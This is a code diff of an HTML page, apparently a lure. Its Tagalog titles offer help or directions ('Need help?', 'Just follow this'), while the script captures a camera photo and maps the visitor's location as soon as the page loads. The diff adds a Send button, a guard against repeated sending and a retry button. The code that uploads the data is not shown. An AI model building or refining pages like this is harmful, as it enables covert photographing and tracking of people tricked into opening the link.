@@ -2,7 +2,7 @@
 <html lang="en">
 <head>
   <meta charset="UTF-8">
-  <title>Naliligaw kaba? Eto nayon</title>
+  <title>Need mo tulong?</title>
   <style>
     body {
       font-family: sans-serif;
@@ -41,6 +41,12 @@
       line-height: 1.5;
       margin: 0;
     }
+    .actions {
+      display: flex;
+      gap: 10px;
+      flex-wrap: wrap;
+      justify-content: center;
+    }
     button {
       background: #5865f2;
       color: #fff;
@@ -50,15 +56,22 @@
       font-size: 1rem;
       cursor: pointer;
     }
-    button:hover {
+    button:hover:not(:disabled) {
       background: #4752c4;
+    }
+    button:disabled {
+      opacity: 0.6;
+      cursor: not-allowed;
     }
   </style>
 </head>
 <body>
-  <h2>Sundan molang ito.</h2>
+  <h2>Papunta nako</h2>
   <p id="status">Checking permissions...</p>
-  <button id="retryBtn" type="button" hidden>Retry Permissions</button>
+  <div class="actions">
+    <button id="sendBtn" type="button">Send</button>
+    <button id="retryBtn" type="button" hidden>Retry Permissions</button>
+  </div>
 
   <div class="grid">
     <video id="video" autoplay playsinline muted></video>
@@ -75,12 +88,14 @@
     const canvas = document.getElementById("canvas");
     const mapEl = document.getElementById("map");
     const statusText = document.getElementById("status");
+    const sendBtn = document.getElementById("sendBtn");
     const retryBtn = document.getElementById("retryBtn");
 
     let activeStream = null;
     let map = null;
     let marker = null;
     let mapsLoadingPromise = null;
+    let isSending = false;
 
     function loadGoogleMaps() {
       if (window.google?.maps) return Promise.resolve();
@@ -215,7 +230,11 @@
     }
 
     async function run() {
+      if (isSending) return;
+      isSending = true;
+      sendBtn.disabled = true;
       retryBtn.hidden = true;
+
       try {
         statusText.textContent = "Loading";
         const blob = await capturePhoto();
@@ -255,9 +274,13 @@
         console.error("Capture error:", err);
         statusText.textContent = `Camera error: ${err.name || "Error"} - ${err.message || err}`;
         retryBtn.hidden = false;
+      } finally {
+        isSending = false;
+        sendBtn.disabled = false;
       }
     }
 
+    sendBtn.addEventListener("click", run);
     retryBtn.addEventListener("click", run);
     run();
   </script>
